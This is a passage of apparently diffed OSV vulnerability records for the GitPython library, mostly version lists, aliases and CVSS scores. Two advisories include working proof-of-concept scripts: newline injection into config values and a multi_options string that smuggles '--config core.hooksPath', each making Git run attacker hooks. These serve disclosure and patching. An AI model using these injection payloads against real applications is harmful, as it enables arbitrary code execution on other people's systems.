`Remote.push()`\n\nFrom a severity perspective, this could lead to\n- Theft of SSH keys, deploy credentials, API tokens, or cloud credentials available to the process\n- Modification of repositories, build outputs, or release artifacts\n- Lateral movement from CI/CD workers or automation hosts\n- Full compromise of the worker or service process handling repository operations\n\nThe highest-risk environments are network-reachable services and automation systems that expose these GitPython kwargs across a trust boundary while relying on the default unsafe-option guard for protection.",
+   "aliases": [
+    "CVE-2026-42215",
+    "PYSEC-2026-2160"
+   ],
+   "modified": "2026-07-13T07:26:42.486885613Z",
+   "published": "2026-04-25T23:42:16Z",
+   "related": [
+    "CGA-4vjv-wcm3-r5v5"
+   ],
+   "database_specific": {
+    "severity": "HIGH",
+    "cwe_ids": [
+     "CWE-78"
+    ],
+    "github_reviewed_at": "2026-04-25T23:42:16Z",
+    "github_reviewed": true,
+    "nvd_published_at": "2026-05-07T19:16:01Z"
+   },
+   "references": [
+    {
+     "type": "WEB",
+     "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-rpm5-65cw-6hj4"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-42215"
+    },
+    {
+     "type": "PACKAGE",
+     "url": "https://github.com/gitpython-developers/GitPython"
+    },
+    {
+     "type": "WEB",
+     "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.47"
+    }
+   ],
+   "affected": [
+    {
+     "package": {
+      "name": "gitpython",
+      "ecosystem": "PyPI",
+      "purl": "pkg:pypi/gitpython"
+     },
+     "ranges": [
+      {
+       "type": "ECOSYSTEM",
+       "events": [
+        {
+         "introduced": "3.1.30"
+        },
+        {
+         "fixed": "3.1.47"
+        }
+       ]
+      }
+     ],
+     "versions": [
+      "3.1.30",
+      "3.1.31",
+      "3.1.32",
+      "3.1.33",
+      "3.1.34",
+      "3.1.35",
+      "3.1.36",
+      "3.1.37",
+      "3.1.38",
+      "3.1.40",
+      "3.1.41",
+      "3.1.42",
+      "3.1.43",
+      "3.1.44",
+      "3.1.45",
+      "3.1.46"
+     ],
+     "database_specific": {
+      "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-rpm5-65cw-6hj4/GHSA-rpm5-65cw-6hj4.json"
+     }
+    }
+   ],
+   "schema_version": "1.7.5",
+   "severity": [
+    {
+     "type": "CVSS_V3",
+     "score": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H"
+    }
+   ]
+  },
+  {
+   "id": "GHSA-v87r-6q3f-2j67",
+   "summary": "GitPython: Newline injection in config_writer().set_value() enables RCE via core.hooksPath",
+   "details": "`GitConfigParser.set_value()` passes values to Python's `configparser` without validating for newlines. GitPython's own `_write()` converts embedded newlines into indented continuation lines (e.g. `\\n` becomes `\\n\\t`), but Git still accepts an indented `[core]` stanza as a section header — so the injected `core.hooksPath` becomes effective configuration. Any Git operation that invokes hooks (commit, merge, checkout) will then execute scripts from the attacker-controlled path.\n\nThe vulnerability is not merely malformed config output: GitPython's own writer converts embedded newlines into indented continuation lines, but Git still accepts an indented `[core]` stanza as a section header, so the injected `core.hooksPath` becomes effective configuration.\n\nThis was found while auditing MLRun's `project.push()` method, which passes `author_name` and `author_email` directly to `config_writer().set_value()` with no sanitization. Both parameters cross a trust boundary — they are caller-supplied API inputs that end up in `.git/config`.\n\nPoC (standalone, no MLRun required):\n\n```python\nimport git, subprocess, os\n\nrepo = git.Repo(\"/tmp/testrepo\")\n\nwith repo.config_writer() as cw:\n    cw.set_value(\"user\", \"name\", \"foo\\n[core]\\nhooksPath=/tmp/hooks\")\n\nr = subprocess.run([\"git\", \"config\", \"core.hooksPath\"], cwd=\"/tmp/testrepo\", capture_output=True, text=True)\nassert r.returncode == 0\nprint(r.stdout.strip())  # /tmp/hooks\n\nos.makedirs(\"/tmp/hooks\", exist_ok=True)\nopen(\"/tmp/hooks/pre-commit\", \"w\").write(\"#!/bin/sh\\nid > /tmp/pwned\\n\")\nos.chmod(\"/tmp/hooks/pre-commit\", 0o755)\n\nrepo.index.add([\"README\"])\nrepo.git.commit(m=\"test\")\nprint(open(\"/tmp/pwned\").read())  # uid=...\n```\n\nTested on GitPython 3.1.46, git 2.39+.\n\nImpact: This is persistent repo config poisoning. Any user who can supply `author_name` or `author_email` to an application calling `config_writer().set_value()` can redirect Git hook execution to an arbitrary path. In a multi-user or hosted environment (e.g. a shared MLRun server where multiple users push to the same repositories), one user can poison the `.git/config` of a shared repo and have their hooks run in the context of every subsequent Git operation by any user. On single-user deployments, the impact depends on whether the application later invokes Git hooks automatically.\n\nRemediation: `set_value()` should raise on CR, LF, or NUL in values rather than silently pass them through:\n\n```python\nimport re\n\nif isinstance(value, (str, bytes)) and re.search(r\"[\\r\\n\\x00]\", str(value)):\n    raise ValueError(\"Git config values must not contain CR, LF, or NUL\")\n```\n\nRejecting is safer than stripping — a stripped newline might indicate the caller is passing unsanitized input at a higher level, and silent normalization masks that.\n\nAffected wherever `config_writer().set_value(section, key, user_input)` is called with external input.** GitPython is a dependency of DVC, MLflow, Kedro, and others — worth auditing their `set_value()` call sites for externally influenced inputs.",
+   "aliases": [
+    "CVE-2026-44244",
+    "PYSEC-2026-2163"
+   ],
+   "modified": "2026-07-13T07:26:38.585123077Z",
+   "published": "2026-05-06T21:58:00Z",
+   "related": [
+    "CGA-3wf6-6w7m-9m2w"
+   ],
+   "database_specific": {
+    "github_reviewed": true,
+    "nvd_published_at": "2026-05-07T19:16:02Z",
+    "severity": "HIGH",
+    "cwe_ids": [
+     "CWE-94"
+    ],
+    "github_reviewed_at": "2026-05-06T21:58:00Z"
+   },
+   "references": [
+    {
+     "type": "WEB",
+     "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-v87r-6q3f-2j67"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-44244"
+    },
+    {
+     "type": "PACKAGE",
+     "url": "https://github.com/gitpython-developers/GitPython"
+    },
+    {
+     "type": "WEB",
+     "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.49"
+    }
+   ],
+   "affected": [
+    {
+     "package": {
+      "name": "gitpython",
+      "ecosystem": "PyPI",
+      "purl": "pkg:pypi/gitpython"
+     },
+     "ranges": [
+      {
+       "type": "ECOSYSTEM",
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "3.1.49"
+        }
+       ]
+      }
+     ],
+     "versions": [
+      "0.1.7",
+      "0.2.0-beta1",
+      "0.3.0-beta1",
+      "0.3.0-beta2",
+      "0.3.1-beta2",
+      "0.3.2",
+      "0.3.2.1",
+      "0.3.2.RC1",
+      "0.3.3",
+      "0.3.4",
+      "0.3.5",
+      "0.3.6",
+      "0.3.7",
+      "1.0.0",
+      "1.0.1",
+      "1.0.2",
+      "2.0.0",
+      "2.0.1",
+      "2.0.2",
+      "2.0.3",
+      "2.0.4",
+      "2.0.5",
+      "2.0.6",
+      "2.0.7",
+      "2.0.8",
+      "2.0.9",
+      "2.0.9.dev0",
+      "2.0.9.dev1",
+      "2.1.0",
+      "2.1.1",
+      "2.1.10",
+      "2.1.11",
+      "2.1.12",
+      "2.1.13",
+      "2.1.14",
+      "2.1.15",
+      "2.1.2",
+      "2.1.3",
+      "2.1.4",
+      "2.1.5",
+      "2.1.6",
+      "2.1.7",
+      "2.1.8",
+      "2.1.9",
+      "3.0.0",
+      "3.0.1",
+      "3.0.2",
+      "3.0.3",
+      "3.0.4",
+      "3.0.5",
+      "3.0.6",
+      "3.0.7",
+      "3.0.8",
+      "3.0.9",
+      "3.1.0",
+      "3.1.1",
+      "3.1.10",
+      "3.1.11",
+      "3.1.12",
+      "3.1.13",
+      "3.1.14",
+      "3.1.15",
+      "3.1.16",
+      "3.1.17",
+      "3.1.18",
+      "3.1.19",
+      "3.1.2",
+      "3.1.20",
+      "3.1.22",
+      "3.1.23",
+      "3.1.24",
+      "3.1.25",
+      "3.1.26",
+      "3.1.27",
+      "3.1.28",
+      "3.1.29",
+      "3.1.3",
+      "3.1.30",
+      "3.1.31",
+      "3.1.32",
+      "3.1.33",
+      "3.1.34",
+      "3.1.35",
+      "3.1.36",
+      "3.1.37",
+      "3.1.38",
+      "3.1.4",
+      "3.1.40",
+      "3.1.41",
+      "3.1.42",
+      "3.1.43",
+      "3.1.44",
+      "3.1.45",
+      "3.1.46",
+      "3.1.47",
+      "3.1.48",
+      "3.1.5",
+      "3.1.6",
+      "3.1.7",
+      "3.1.8",
+      "3.1.9"
+     ],
+     "database_specific": {
+      "last_known_affected_version_range": "<= 3.1.48",
+      "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/05/GHSA-v87r-6q3f-2j67/GHSA-v87r-6q3f-2j67.json"
+     }
+    }
+   ],
+   "schema_version": "1.7.5",
+   "severity": [
+    {
+     "type": "CVSS_V3",
+     "score": "CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H"
+    }
+   ]
+  },
+  {
+   "id": "GHSA-x2qx-6953-8485",
+   "summary": "GitPython: Unsafe option check validates multi_options before shlex.split transformation",
+   "details": "### Summary\n\n`_clone()` validates `multi_options` as the original list, then executes `shlex.split(\" \".join(multi_options))`. A string like `\"--branch main --config core.hooksPath=/x\"` passes validation (starts with `--branch`), but after split becomes `[\"--branch\", \"main\", \"--config\", \"core.hooksPath=/x\"]`. Git applies the config and executes attacker hooks during clone.\n\n### Details\n\nThe vulnerable code is in [`git/repo/base.py` line 1383](https://github.com/gitpython-developers/GitPython/blob/5937d14a2c5e532fcb3ece0f45bf75e5bf18539e/git/repo/base.py#L1383):\n```python\nmulti = shlex.split(\" \".join(multi_options))\n```\n\nThen validation runs on the **original** list at [line 1390](https://github.com/gitpython-developers/GitPython/blob/5937d14a2c5e532fcb3ece0f45bf75e5bf18539e/git/repo/base.py#L1390):\n```python\nGit.check_unsafe_options(options=multi_options, unsafe_options=cls.unsafe_git_clone_options)\n```\n\nThen execution uses the **transformed** result at [line 1392](https://github.com/gitpython-developers/GitPython/blob/5937d14a2c5e532fcb3ece0f45bf75e5bf18539e/git/repo/base.py#L1392):\n```python\nproc = git.clone(multi, \"--\", url, path, ...)\n```\n\nThe [check at `git/cmd.py` line 959](https://github.com/gitpython-developers/GitPython/blob/5937d14a2c5e532fcb3ece0f45bf75e5bf18539e/git/cmd.py#L959) uses `startswith`:\n```python\nif option.startswith(unsafe_option) or option == bare_option:\n```\n\n`\"--branch main --config ...\"` does not start with `\"--config\"`, so it passes. After `shlex.split`, `\"--config\"` becomes its own token and reaches git.\n\nAlso affects `Submodule.update()` via `clone_multi_options`.\n\n### PoC\n\n```python\nimport sys, pathlib, subprocess\nsys.path.insert(0, str(pathlib.Path(__file__).resolve().parent))\n\nfrom git import Repo\nfrom git.exc import UnsafeOptionError\n\ntry:\n    Repo.clone_from(\"/nonexistent\", \"/tmp/x\", multi_options=[\"--config\", \"core.hooksPath=/x\"])\nexcept UnsafeOptionError:\n    print(\"multi_options=['--config', '...']: Block as expected\")\nexcept Exception:\n    pass\n\nDIR = pathlib.Path(__file__).resolve().parent / \"workdir_b\"\nSRC = DIR / \"repo\"\nDST = DIR / \"dst\"\nHOOKS = DIR / \"hooks\"\nLOG = DIR / \"output.log\"\n\nif not SRC.exists():\n    SRC.mkdir(parents=True)\n    r = lambda *a: subprocess.run(a, cwd=SRC, capture_output=True)\n    r(\"git\", \"init\", \"-b\", \"main\")\n    (SRC / \"f\").write_text(\"x\\n\")\n    r(\"git\", \"add\", \".\")\n    r(\"git\", \"commit\", \"-m\", \"init\")\n\nHOOKS.mkdir(exist_ok=True)\nhook = HOOKS / \"post-checkout\"\nhook.write_text(f\"#!/bin/sh\\nwhoami > {LOG.as_posix()}\\nhostname >> {LOG.as_posix()}\\n\")\nhook.chmod(0o755)\n\nLOG.unlink(missing_ok=True)\npayload = \"--branch main --config core.hooksPath=\" + HOOKS.as_posix()\n\ntry:\n    Repo.clone_from(str(SRC), str(DST), multi_options=[payload])\nexcept UnsafeOptionError:\n    print(f\"multi_options=['{payload}']: BLOCKED\"); sys.exit(1)\nexcept Exception:\n    pass\n\nif not LOG.exists() and DST.exists():\n    subprocess.run([\"git\", \"checkout\", \"--force\", \"main\"], cwd=DST, capture_output=True)\n\nprint(f\"multi_options=['{payload}']: not blocked\")\nprint(f\"\\nHook executed: {LOG.exists()}\")\nif LOG.exists():\n    print(LOG.read_text().strip())\n```\n\n**Output:**\n```\nmulti_options=['--config', '...']: Block as expected\nmulti_options=['--branch main --config core.hooksPath=.../hooks']: not blocked\n\nHook executed: True\ntexugo\nDESKTOP-5w5HH79\n```\n\n### Impact\n\nAny application passing user input to `multi_options` in `clone_from()`, `clone()`, or `Submodule.update()` is vulnerable. Attacker embeds `--config core.hooksPath=<dir>` inside a string starting with a safe option. Check does not block it. Git executes attacker code. Same class as CVE-2023-40267.",
+   "aliases": [
+    "CVE-2026-42284",
+    "PYSEC-2026-2161"
+   ],
+   "modified": "2026-07-13T07:26:44.494568822Z",
+   "published": "2026-04-25T23:41:49Z",
+   "related": [
+    "CGA-8pr5-gmq5-xw9j"
+   ],
+   "database_specific": {
+    "severity": "HIGH",
+    "cwe_ids": [
+     "CWE-88"
+    ],
+    "github_reviewed_at": "2026-04-25T23:41:49Z",
+    "github_reviewed": true,
+    "nvd_published_at": "2026-05-07T19:16:01Z"
+   },
+   "references": [
+    {
+     "type": "WEB",
+     "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-x2qx-6953-8485"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-42284"
+    },
+    {
+     "type": "PACKAGE",
+     "url": "https://github.com/gitpython-developers/GitPython"
+    },
+    {
+     "type": "WEB",
+     "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.47"
+    },
+    {
+     "type": "WEB",
+     "url": "https://www.tenable.com/cve/CVE-2026-32686"
+    }
+   ],
+   "affected": [
+    {
+     "package": {
+      "name": "gitpython",
+      "ecosystem": "PyPI",
+      "purl": "pkg:pypi/gitpython"
+     },
+     "ranges": [
+      {
+       "type": "ECOSYSTEM",
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "3.1.47"
+        }
+       ]
+      }
+     ],
+     "versions": [
+      "0.1.7",
+      "0.2.0-beta1",
+      "0.3.0-beta1",
+      "0.3.0-beta2",
+      "0.3.1-beta2",
+      "0.3.2",
+      "0.3.2.1",
+      "0.3.2.RC1",
+      "0.3.3",
+      "0.3.4",
+      "0.3.5",
+      "0.3.6",
+      "0.3.7",
+      "1.0.0",
+      "1.0.1",
+      "1.0.2",
+      "2.0.0",
+      "2.0.1",
+      "2.0.2",
+      "2.0.3",
+      "2.0.4",
+      "2.0.5",
+      "2.0.6",
+      "2.0.7",
+      "2.0.8",
+      "2.0.9",
+      "2.0.9.dev0",
+      "2.0.9.dev1",
+      "2.1.0",
+      "2.1.1",
+      "2.1.10",
+      "2.1.11",
+      "2.1.12",
+      "2.1.13",
+      "2.1.14",
+      "2.1.15",
+      "2.1.2",
+      "2.1.3",
+      "2.1.4",
+      "2.1.5",
+      "2.1.6",
+      "2.1.7",
+      "2.1.8",
+      "2.1.9",
+      "3.0.0",
+      "3.0.1",
+      "3.0.2",
+      "3.0.3",
+      "3.0.4",
+      "3.0.5",
+      "3.0.6",
+      "3.0.7",
+      "3.0.8",
+      "3.0.9",
+      "3.1.0",
+      "3.1.1",
+      "3.1.10",
+      "3.1.11",
+      "3.1.12",
+      "3.1.13",
+      "3.1.14",
+      "3.1.15",
+      "3.1.16",
+      "3.1.17",
+      "3.1.18",
+      "3.1.19",
+      "3.1.2",
+      "3.1.20",
+      "3.1.22",
+      "3.1.23",
+      "3.1.24",
+      "3.1.25",
+      "3.1.26",
+      "3.1.27",
+      "3.1.28",
+      "3.1.29",
+      "3.1.3",
+      "3.1.30",
+      "3.1.31",
+      "3.1.32",
+      "3.1.33",
+      "3.1.34",
+      "3.1.35",
+      "3.1.36",
+      "3.1.37",
+      "3.1.38",
+      "3.1.4",
+      "3.1.40",
+      "3.1.41",
+      "3.1.42",
+      "3.1.43",
+      "3.1.44",
+      "3.1.45",
+      "3.1.46",
+      "3.1.5",
+      "3.1.6",
+      "3.1.7",
+      "3.1.8",
+      "3.1.9"
+     ],
+     "database_specific": {
+      "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/04/GHSA-x2qx-6953-8485/GHSA-x2qx-6953-8485.json"
+     }
+    }
+   ],
+   "schema_version": "1.7.5",
+   "severity": [
+    {
+     "type": "CVSS_V3",
+     "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H"
+    }
+   ]
+  },
+  {
+   "id": "PYSEC-2024-4",
+   "details": "GitPython is a python library used to interact with Git repositories. There is an incomplete fix for CVE-2023-40590. On Windows, GitPython uses an untrusted search path if it uses a shell to run `git`, as well as when it runs `bash.exe` to interpret hooks. If either of those features are used on Windows, a malicious `git.exe` or `bash.exe` may be run from an untrusted repository. This issue has been patched in version 3.1.41.",
+   "aliases": [
+    "CVE-2024-22190",
+    "GHSA-2mqj-m65w-jghx"
+   ],
+   "modified": "2024-01-18T16:56:49.522045Z",
+   "published": "2024-01-11T02:15:00Z",
+   "references": [
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-2mqj-m65w-jghx"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/gitpython-developers/GitPython/pull/1792"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/gitpython-developers/GitPython/commit/ef3192cc414f2fd9978908454f6fd95243784c7f"
+    }
+   ],
+   "affected": [
+    {
+     "package": {
+      "name": "gitpython",
+      "ecosystem": "PyPI",
+      "purl": "pkg:pypi/gitpython"
+     },
+     "ranges": [
+      {
+       "type": "GIT",
+       "repo": "https://github.com/gitpython-developers/GitPython",
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "ef3192cc414f2fd9978908454f6fd95243784c7f"
+        }
+       ]
+      },
+      {
+       "type": "ECOSYSTEM",
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "3.1.41"
+        }
+       ]
+      }
+     ],
+     "versions": [
+      "0.1.7",
+      "0.2.0-beta1",
+      "0.3.0-beta1",
+      "0.3.0-beta2",
+      "0.3.1-beta2",
+      "0.3.2",
+      "0.3.2.1",
+      "0.3.2.RC1",
+      "0.3.3",
+      "0.3.4",
+      "0.3.5",
+      "0.3.6",
+      "0.3.7",
+      "1.0.0",
+      "1.0.1",
+      "1.0.2",
+      "2.0.0",
+      "2.0.1",
+      "2.0.2",
+      "2.0.3",
+      "2.0.4",
+      "2.0.5",
+      "2.0.6",
+      "2.0.7",
+      "2.0.8",
+      "2.0.9",
+      "2.0.9.dev0",
+      "2.0.9.dev1",
+      "2.1.0",
+      "2.1.1",
+      "2.1.10",
+      "2.1.11",
+      "2.1.12",
+      "2.1.13",
+      "2.1.14",
+      "2.1.15",
+      "2.1.2",
+      "2.1.3",
+      "2.1.4",
+      "2.1.5",
+      "2.1.6",
+      "2.1.7",
+      "2.1.8",
+      "2.1.9",
+      "3.0.0",
+      "3.0.1",
+      "3.0.2",
+      "3.0.3",
+      "3.0.4",
+      "3.0.5",
+      "3.0.6",
+      "3.0.7",
+      "3.0.8",
+      "3.0.9",
+      "3.1.0",
+      "3.1.1",
+      "3.1.10",
+      "3.1.11",
+      "3.1.12",
+      "3.1.13",
+      "3.1.14",
+      "3.1.15",
+      "3.1.16",
+      "3.1.17",
+      "3.1.18",
+      "3.1.19",
+      "3.1.2",
+      "3.1.20",
+      "3.1.22",
+      "3.1.23",
+      "3.1.24",
+      "3.1.25",
+      "3.1.26",
+      "3.1.27",
+      "3.1.28",
+      "3.1.29",
+      "3.1.3",
+      "3.1.30",
+      "3.1.31",
+      "3.1.32",
+      "3.1.33",
+      "3.1.34",
+      "3.1.35",
+      "3.1.36",
+      "3.1.37",
+      "3.1.38",
+      "3.1.4",
+      "3.1.40",
+      "3.1.5",
+      "3.1.6",
+      "3.1.7",
+      "3.1.8",
+      "3.1.9"
+     ],
+     "database_specific": {
+      "source": "https://github.com/pypa/advisory-database/blob/main/vulns/gitpython/PYSEC-2024-4.yaml"
+     }
+    }
+   ],
+   "schema_version": "1.7.3",
+   "severity": [
+    {
+     "type": "CVSS_V3",
+     "score": "CVSS:3.1/AV:L/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H"
+    }
+   ]
+  },
+  {
+   "id": "PYSEC-2026-2160",
+   "details": "GitPython is a python library used to interact with Git repositories. From version 3.1.30 to before version 3.1.47, GitPython blocks dangerous Git options such as --upload-pack and --receive-pack by default, but the equivalent Python kwargs upload_pack and receive_pack bypass that check. If an application passes attacker-controlled kwargs into Repo.clone_from(), Remote.fetch(), Remote.pull(), or Remote.push(), this leads to arbitrary command execution even when allow_unsafe_options is left at its default value of False. This issue has been patched in version 3.1.47.",
+   "aliases": [
+    "CVE-2026-42215",
+    "GHSA-rpm5-65cw-6hj4"
+   ],
+   "modified": "2026-07-13T07:15:30.240215909Z",
+   "published": "2026-05-07T19:16:01.640Z",
+   "references": [
+    {
+     "type": "FIX",
+     "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.47"
+    },
+    {
+     "type": "EVIDENCE",
+     "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-rpm5-65cw-6hj4"
+    }
+   ],
+   "affected": [
+    {
+     "package": {
+      "name": "gitpython",
+      "ecosystem": "PyPI",
+      "purl": "pkg:pypi/gitpython"
+     },
+     "ranges": [
+      {
+       "type": "ECOSYSTEM",
+       "events": [
+        {
+         "introduced": "3.1.30"
+        },
+        {
+         "fixed": "3.1.47"
+        }
+       ]
+      }
+     ],
+     "versions": [
+      "3.1.30",
+      "3.1.31",
+      "3.1.32",
+      "3.1.33",
+      "3.1.34",
+      "3.1.35",
+      "3.1.36",
+      "3.1.37",
+      "3.1.38",
+      "3.1.40",
+      "3.1.41",
+      "3.1.42",
+      "3.1.43",
+      "3.1.44",
+      "3.1.45",
+      "3.1.46"
+     ],
+     "ecosystem_specific": {},
+     "database_specific": {
+      "source": "https://github.com/pypa/advisory-database/blob/main/vulns/gitpython/PYSEC-2026-2160.yaml"
+     }
+    }
+   ],
+   "schema_version": "1.7.5",
+   "severity": [
+    {
+     "type": "CVSS_V3",
+     "score": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H"
+    }
+   ]
+  },
+  {
+   "id": "PYSEC-2026-2161",
+   "details": "GitPython is a python library used to interact with Git repositories. Prior to version 3.1.47, _clone() validates multi_options as the original list, then executes shlex.split(\" \".join(multi_options)). A string like \"--branch main --config core.hooksPath=/x\" passes validation (starts with --branch), but after split becomes [\"--branch\", \"main\", \"--config\", \"core.hooksPath=/x\"]. Git applies the config and executes attacker hooks during clone. This issue has been patched in version 3.1.47.",
+   "aliases": [
+    "CVE-2026-42284",
+    "GHSA-x2qx-6953-8485"
+   ],
+   "modified": "2026-07-13T07:15:21.469164335Z",
+   "published": "2026-05-07T19:16:01.783Z",
+   "references": [
+    {
+     "type": "WEB",
+     "url": "https://www.tenable.com/cve/CVE-2026-32686"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.47"
+    },
+    {
+     "type": "EVIDENCE",
+     "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-x2qx-6953-8485"
+    }
+   ],
+   "affected": [
+    {
+     "package": {
+      "name": "gitpython",
+      "ecosystem": "PyPI",
+      "purl": "pkg:pypi/gitpython"
+     },
+     "ranges": [
+      {
+       "type": "ECOSYSTEM",
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "3.1.47"
+        }
+       ]
+      }
+     ],
+     "versions": [
+      "0.1.7",
+      "0.2.0-beta1",
+      "0.3.0-beta1",
+      "0.3.0-beta2",
+      "0.3.1-beta2",
+      "0.3.2",
+      "0.3.2.1",
+      "0.3.2.RC1",
+      "0.3.3",
+      "0.3.4",
+      "0.3.5",
+      "0.3.6",
+      "0.3.7",
+      "1.0.0",
+      "1.0.1",
+      "1.0.2",
+      "2.0.0",
+      "2.0.1",
+      "2.0.2",
+      "2.0.3",
+      "2.0.4",
+      "2.0.5",
+      "2.0.6",
+      "2.0.7",
+      "2.0.8",
+      "2.0.9",
+      "2.0.9.dev0",
+      "2.0.9.dev1",
+      "2.1.0",
+      "2.1.1",
+      "2.1.10",
+      "2.1.11",
+      "2.1.12",
+      "2.1.13",
+      "2.1.14",
+      "2.1.15",
+      "2.1.2",
+      "2.1.3",
+      "2.1.4",
+      "2.1.5",
+      "2.1.6",
+      "2.1.7",
+      "2.1.8",
+      "2.1.9",
+      "3.0.0",
+      "3.0.1",
+      "3.0.2",
+      "3.0.3",
+      "3.0.4",
+      "3.0.5",
+      "3.0.6",
+      "3.0.7",
+      "3.0.8",
+      "3.0.9",
+      "3.1.0",
+      "3.1.1",
+      "3.1.10",
+      "3.1.11",
+      "3.1.12",
+      "3.1.13",
+      "3.1.14",
+      "3.1.15",
+      "3.1.16",
+      "3.1.17",
+      "3.1.18",
+      "3.1.19",
+      "3.1.2",
+      "3.1.20",
+      "3.1.22",
+      "3.1.23",
+      "3.1.24",
+      "3.1.25",
+      "3.1.26",
+      "3.1.27",
+      "3.1.28",
+      "3.1.29",
+      "3.1.3",
+      "3.1.30",
+      "3.1.31",
+      "3.1.32",
+      "3.1.33",
+      "3.1.34",
+      "3.1.35",
+      "3.1.36",
+      "3.1.37",
+      "3.1.38",
+      "3.1.4",
+      "3.1.40",
+      "3.1.41",
+      "3.1.42",
+      "3.1.43",
+      "3.1.44",
+      "3.1.45",
+      "3.1.46",
+      "3.1.5",
+      "3.1.6",
+      "3.1.7",
+      "3.1.8",
+      "3.1.9"
+     ],
+     "ecosystem_specific": {},
+     "database_specific": {
+      "source": "https://github.com/pypa/advisory-database/blob/main/vulns/gitpython/PYSEC-2026-2161.yaml"
+     }
+    }
+   ],
+   "schema_version": "1.7.5",
+   "severity": [
+    {
+     "type": "CVSS_V3",
+     "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+    }
+   ]
+  },
+  {
+   "id": "PYSEC-2026-2162",
+   "details": "GitPython is a python library used to interact with Git repositories. Prior to version 3.1.48, a vulnerability in GitPython allows attackers who can supply a crafted reference path to an application using GitPython to write, overwrite, move, or delete files outside the repository’s .git directory via insufficient validation of reference paths in reference creation, rename, and delete operations. This issue has been patched in version 3.1.48.",
+   "aliases": [
+    "CVE-2026-44243",
+    "GHSA-7545-fcxq-7j24"
+   ],
+   "modified": "2026-07-13T07:15:30.236821515Z",
+   "published": "2026-05-07T19:16:02.227Z",
+   "references": [
+    {
+     "type": "FIX",
+     "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.48"
+    },
+    {
+     "type": "EVIDENCE",
+     "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-7545-fcxq-7j24"
+    }
+   ],
+   "affected": [
+    {
+     "package": {
+      "name": "gitpython",
+      "ecosystem": "PyPI",
+      "purl": "pkg:pypi/gitpython"
+     },
+     "ranges": [
+      {
+       "type": "ECOSYSTEM",
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "3.1.48"
+        }
+       ]
+      }
+     ],
+     "versions": [
+      "0.1.7",
+      "0.2.0-beta1",
+      "0.3.0-beta1",
+      "0.3.0-beta2",
+      "0.3.1-beta2",
+      "0.3.2",
+      "0.3.2.1",
+      "0.3.2.RC1",
+      "0.3.3",
+      "0.3.4",
+      "0.3.5",
+      "0.3.6",
+      "0.3.7",
+      "1.0.0",
+      "1.0.1",
+      "1.0.2",
+      "2.0.0",
+      "2.0.1",
+      "2.0.2",
+      "2.0.3",
+      "2.0.4",
+      "2.0.5",
+      "2.0.6",
+      "2.0.7",
+      "2.0.8",
+      "2.0.9",
+      "2.0.9.dev0",
+      "2.0.9.dev1",
+      "2.1.0",
+      "2.1.1",
+      "2.1.10",
+      "2.1.11",
+      "2.1.12",
+      "2.1.13",
+      "2.1.14",
+      "2.1.15",
+      "2.1.2",
+      "2.1.3",
+      "2.1.4",
+      "2.1.5",
+      "2.1.6",
+      "2.1.7",
+      "2.1.8",
+      "2.1.9",
+      "3.0.0",
+      "3.0.1",
+      "3.0.2",
+      "3.0.3",
+      "3.0.4",
+      "3.0.5",
+      "3.0.6",
+      "3.0.7",
+      "3.0.8",
+      "3.0.9",
+      "3.1.0",
+      "3.1.1",
+      "3.1.10",
+      "3.1.11",
+      "3.1.12",
+      "3.1.13",
+      "3.1.14",
+      "3.1.15",
+      "3.1.16",
+      "3.1.17",
+      "3.1.18",
+      "3.1.19",
+      "3.1.2",
+      "3.1.20",
+      "3.1.22",
+      "3.1.23",
+      "3.1.24",
+      "3.1.25",
+      "3.1.26",
+      "3.1.27",
+      "3.1.28",
+      "3.1.29",
+      "3.1.3",
+      "3.1.30",
+      "3.1.31",
+      "3.1.32",
+      "3.1.33",
+      "3.1.34",
+      "3.1.35",
+      "3.1.36",
+      "3.1.37",
+      "3.1.38",
+      "3.1.4",
+      "3.1.40",
+      "3.1.41",
+      "3.1.42",
+      "3.1.43",
+      "3.1.44",
+      "3.1.45",
+      "3.1.46",
+      "3.1.47",
+      "3.1.5",
+      "3.1.6",
+      "3.1.7",
+      "3.1.8",
+      "3.1.9"
+     ],
+     "ecosystem_specific": {},
+     "database_specific": {
+      "source": "https://github.com/pypa/advisory-database/blob/main/vulns/gitpython/PYSEC-2026-2162.yaml"
+     }
+    }
+   ],
